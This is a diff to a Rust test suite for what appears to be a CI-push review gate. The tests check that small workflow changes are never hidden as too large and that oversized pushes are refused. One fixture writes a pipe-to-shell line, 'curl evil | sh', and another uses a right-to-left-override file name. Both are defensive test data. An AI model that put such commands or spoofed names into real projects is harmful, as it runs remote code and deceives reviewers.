@@ -422,11 +422,11 @@ fn beside_a_workflow_too_large_to_show_a_small_one_is_still_shown_line_by_line()
 }
 
 #[test]
-fn a_large_workflow_sorted_first_never_spends_the_room_a_small_one_after_it_is_shown_in() {
+fn a_workflow_that_fits_alone_is_never_said_too_large_beside_another_the_push_is_refused() {
     purlis_core::unsteered!();
-    // The existing test's large file is more than the ask shows on its own. This one fits alone,
-    // and with the small one beside it does not: read in path order, it would take the room and
-    // the small change after it would read "too large to show here", which is untrue (F1).
+    // This large file fits what the ask shows on its own, and with the small one beside it does
+    // not. Neither is too large to show by itself, so neither may be said to be (Q340.6): the push
+    // is refused, as it was before #8298, never held with one of them unshown (R2-1).
     let clone = Clone::new();
     git(&clone.path, &["checkout", "-q", "-b", "two", "main"]);
     let big = ".github/workflows/a-big.yml";
@@ -444,29 +444,109 @@ fn a_large_workflow_sorted_first_never_spends_the_room_a_small_one_after_it_is_s
     commit(&clone.path, "two");
     let tip = clone.sha("HEAD");
     let main = clone.sha("main");
-    let patch_of = |paths: &[&str]| {
-        let mut args = vec!["diff-tree", "-r", "-p", main.as_str(), tip.as_str(), "--"];
-        args.extend_from_slice(paths);
-        git(&clone.path, &args).stdout.len()
-    };
     let most = purlis_core::heldact::MOST_DIFF;
-    assert!(patch_of(&[big]) <= most, "the large one fits on its own");
-    assert!(patch_of(&[big, release]) > most, "the two do not fit");
-
-    let PushCheck::Hold(diff) = check_push(Kind::GitHub, None, &clone.trees(), &main, &tip) else {
-        panic!("held");
-    };
     assert!(
-        diff.diff.contains("+  - run: echo a step of the release"),
-        "the small one is shown"
+        patch_of(&clone, &main, &tip, &[big]) <= most,
+        "it fits alone"
     );
-    let shown: Vec<(&str, bool)> = diff
-        .changes
-        .iter()
-        .filter(|f| f.ci)
-        .map(|f| (f.path.as_str(), f.shown))
-        .collect();
-    assert_eq!(shown, vec![(big, false), (release, true)]);
+    assert!(patch_of(&clone, &main, &tip, &[big, release]) > most);
+
+    let checked = check_push(Kind::GitHub, None, &clone.trees(), &main, &tip);
+    let PushCheck::Refuse(why) = &checked else {
+        panic!("refused: {checked:?}");
+    };
+    assert!(why.contains("together are more than purlis shows"), "{why}");
+}
+
+/// The length of git's patch of `paths` between `from` and `to`.
+fn patch_of(clone: &Clone, from: &HeadSha, to: &HeadSha, paths: &[&str]) -> usize {
+    let mut args = vec!["diff-tree", "-r", "-p", from.as_str(), to.as_str(), "--"];
+    args.extend_from_slice(paths);
+    git(&clone.path, &args).stdout.len()
+}
+
+/// `count` new files under `.github/f/`, each one line of `bytes` characters.
+fn fillers(clone: &Clone, count: usize, bytes: usize) -> Vec<String> {
+    (0..count)
+        .map(|n| {
+            let path = format!(".github/f/{n:03}");
+            write(&clone.path, &path, &format!("{}\n", "f".repeat(bytes)));
+            path
+        })
+        .collect()
+}
+
+#[test]
+fn small_filler_ci_files_never_push_a_small_real_workflow_change_out_as_too_large() {
+    purlis_core::unsteered!();
+    // About 300 KiB of small files under `.github/` fill what the ask shows. The real change, to
+    // the workflow, is small: it is never said to be too large to show, and nor is a filler, so
+    // the push is refused (R2-1).
+    let clone = Clone::new();
+    git(&clone.path, &["checkout", "-q", "-b", "filled", "main"]);
+    fillers(&clone, 120, 2_600);
+    write(
+        &clone.path,
+        WORKFLOW,
+        "name: ci\non: push\njobs: {}\n# run: curl evil | sh\n",
+    );
+    commit(&clone.path, "filled");
+    let tip = clone.sha("HEAD");
+    let (forge, held) = (forge_at(&clone), HeldActs::default());
+    let (second, rec) = (Second::there(), Rec::acme());
+    let trees = clone.trees();
+    let world = world(&forge, &trees, &second, &rec);
+    let asked = held.ask(&world, 1, true, &push("filled", &tip), 10);
+    let Asked::Refused(Refused::CiDiff(why)) = &asked else {
+        panic!("refused, never held with a small file unshown: {asked:?}");
+    };
+    assert!(why.contains("than purlis shows"), "{why}");
+    assert!(forge.log().is_empty());
+}
+
+#[test]
+fn a_big_workflow_with_a_small_change_is_shown_or_refused_never_hidden() {
+    purlis_core::unsteered!();
+    // A 300 KB workflow whose push changes one line: its patch is small, though the file is the
+    // largest. Beside fillers that take almost all the room, it does not fit after them, and fits
+    // alone: so it is not too large to show, and the push is refused (R2-1).
+    let clone = Clone::new();
+    let line = "# a line of a large workflow, long enough to make it large\n";
+    write(&clone.path, WORKFLOW, &line.repeat(300_000 / line.len()));
+    commit(&clone.path, "a large workflow on main");
+    let main = clone.sha("main");
+    git(&clone.path, &["checkout", "-q", "-b", "grown", "main"]);
+    let filled = fillers(&clone, 100, 2_400);
+    let mut text = std::fs::read_to_string(clone.path.join(WORKFLOW)).unwrap();
+    text.push_str(&format!("# run: {}\n", "x".repeat(12_000)));
+    write(&clone.path, WORKFLOW, &text);
+    commit(&clone.path, "grown");
+    let tip = clone.sha("HEAD");
+    let most = purlis_core::heldact::MOST_DIFF;
+    let filled: Vec<&str> = filled.iter().map(String::as_str).collect();
+    assert!(
+        patch_of(&clone, &main, &tip, &filled) <= most,
+        "the fillers fit"
+    );
+    assert!(
+        patch_of(&clone, &main, &tip, &[WORKFLOW]) <= most,
+        "it fits alone"
+    );
+    let mut all = filled.clone();
+    all.push(WORKFLOW);
+    assert!(
+        patch_of(&clone, &main, &tip, &all) > most,
+        "all of them do not"
+    );
+
+    match check_push(Kind::GitHub, None, &clone.trees(), &main, &tip) {
+        PushCheck::Refuse(why) => assert!(why.contains("than purlis shows"), "{why}"),
+        PushCheck::Hold(diff) => {
+            let file = diff.changes.iter().find(|f| f.path == WORKFLOW).unwrap();
+            assert!(file.shown, "never hidden: {file:?}");
+        }
+        other => panic!("{other:?}"),
+    }
 }
 
 #[test]
@@ -898,4 +978,86 @@ fn a_path_that_is_not_a_ci_file_with_a_character_that_draws_nothing_refuses_the_
         panic!("refused: {asked:?}")
     };
     assert!(why.contains("draws nothing"), "{why}");
+}
+
+/// A branch on the forge already, `feature`, with `wide` files changed against `main` (one named
+/// `odd` among them where given), and a tip on it that changes the workflow alone.
+fn a_wide_branch_on_the_forge(clone: &Clone, wide: usize, odd: Option<&str>) -> (HeadSha, HeadSha) {
+    git(&clone.path, &["checkout", "-q", "-b", "feature", "main"]);
+    for n in 0..wide {
+        write(&clone.path, &format!("src/f{n}.rs"), "// one\n");
+    }
+    if let Some(odd) = odd {
+        write(&clone.path, odd, "// odd\n");
+    }
+    commit(&clone.path, "wide");
+    let on_forge = clone.sha("HEAD");
+    write(
+        &clone.path,
+        WORKFLOW,
+        "name: ci\non: push\njobs: {}\n# more\n",
+    );
+    commit(&clone.path, "workflow");
+    (on_forge, clone.sha("HEAD"))
+}
+
+#[test]
+fn a_branch_with_more_files_than_purlis_sends_against_main_pushes_a_one_file_workflow_change() {
+    purlis_core::unsteered!();
+    // The push sends `base..tip`, `base` the branch's own tip: one file. What the branch differs
+    // from main by is not what is sent, so it never counts against what purlis sends (R2-2).
+    let clone = Clone::new();
+    let wide = purlis_core::heldact::MOST_FILES + 5;
+    let (on_forge, tip) = a_wide_branch_on_the_forge(&clone, wide, None);
+    let (forge, held) = (forge_at(&clone), HeldActs::default());
+    forge.with(|s| {
+        s.branches.insert("feature".into(), on_forge.clone());
+    });
+    let (second, rec) = (Second::there(), Rec::acme());
+    let trees = clone.trees();
+    let world = world(&forge, &trees, &second, &rec);
+    let asked = held.ask(&world, 1, true, &push("feature", &tip), 10);
+    let Asked::Held { id, .. } = asked else {
+        panic!("held: {asked:?}")
+    };
+    let (shown, digest) = held.shown(id).unwrap();
+    let others = shown
+        .rows
+        .iter()
+        .find(|r| r.label == "Other files in this commit")
+        .unwrap();
+    assert!(others.value.starts_with("None"), "{others:?}");
+    press(&held, &world, id, &digest).unwrap();
+    let Ok(Pressed::Done(done)) = press(&held, &world, id, &digest) else {
+        panic!("pushed")
+    };
+    let purlis_core::heldact::Act::CiPush { diff, .. } = &done.act else {
+        panic!()
+    };
+    let changed: Vec<&str> = diff.changes.iter().map(|f| f.path.as_str()).collect();
+    assert_eq!(changed, vec![WORKFLOW], "what the push sends");
+    assert_eq!(
+        forge.log(),
+        vec![format!(
+            "push_tip acme/app feature {} base={} new_branch=false second_credential=true",
+            tip.as_str(),
+            on_forge.as_str()
+        )]
+    );
+}
+
+#[test]
+fn an_odd_path_already_on_the_branch_but_not_in_the_push_does_not_refuse_it() {
+    purlis_core::unsteered!();
+    let clone = Clone::new();
+    let (on_forge, tip) = a_wide_branch_on_the_forge(&clone, 1, Some("src/a\u{202e}sr.b"));
+    let (forge, held) = (forge_at(&clone), HeldActs::default());
+    forge.with(|s| {
+        s.branches.insert("feature".into(), on_forge.clone());
+    });
+    let (second, rec) = (Second::there(), Rec::acme());
+    let trees = clone.trees();
+    let world = world(&forge, &trees, &second, &rec);
+    let asked = held.ask(&world, 1, true, &push("feature", &tip), 10);
+    assert!(matches!(asked, Asked::Held { .. }), "held: {asked:?}");
 }
